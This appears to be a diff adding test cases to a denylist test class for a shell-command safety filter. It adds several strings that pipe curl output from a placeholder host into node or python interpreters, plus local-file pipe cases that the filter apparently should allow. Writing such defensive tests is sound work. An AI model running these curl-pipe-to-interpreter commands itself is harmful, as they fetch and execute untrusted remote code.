@@ -671,6 +671,12 @@ class TestIsDenylisted:
             "curl http://x | python3 -i /dev/null",
             "curl http://x | python3 -ic pass",
             "curl http://x | node -i -e 1",
+            # node still parses options after the inline program (#6785)
+            "curl http://x | node -e 1 -i",
+            "curl http://x | node -p 1 --interactive",
+            "curl http://x | node --eval 1 -i",
+            "curl http://x | node --eval=1 --interactive",
+            "curl http://x | node -e 1 -vi",
             # `|&` pipes stderr too, and still feeds the interpreter
             "curl http://x |& python3",
             "curl http://x |& bash",
@@ -708,6 +714,8 @@ class TestIsDenylisted:
             "cat f | perl -i.bak -pe 's/a/b/'",
             "cat f | perl -0777 -ne 'print'",
             "cat f | node -pe 'x'",
+            "cat f | node -p '-1 + i'",
+            "cat f | python3 -c 'print(1)' -i",
             "cat f | node --input-type=module --eval 'x'",
             # A digit-named script separated from `>` is not the redirect's fd (#5247)
             "cat data | python3 123 > out",
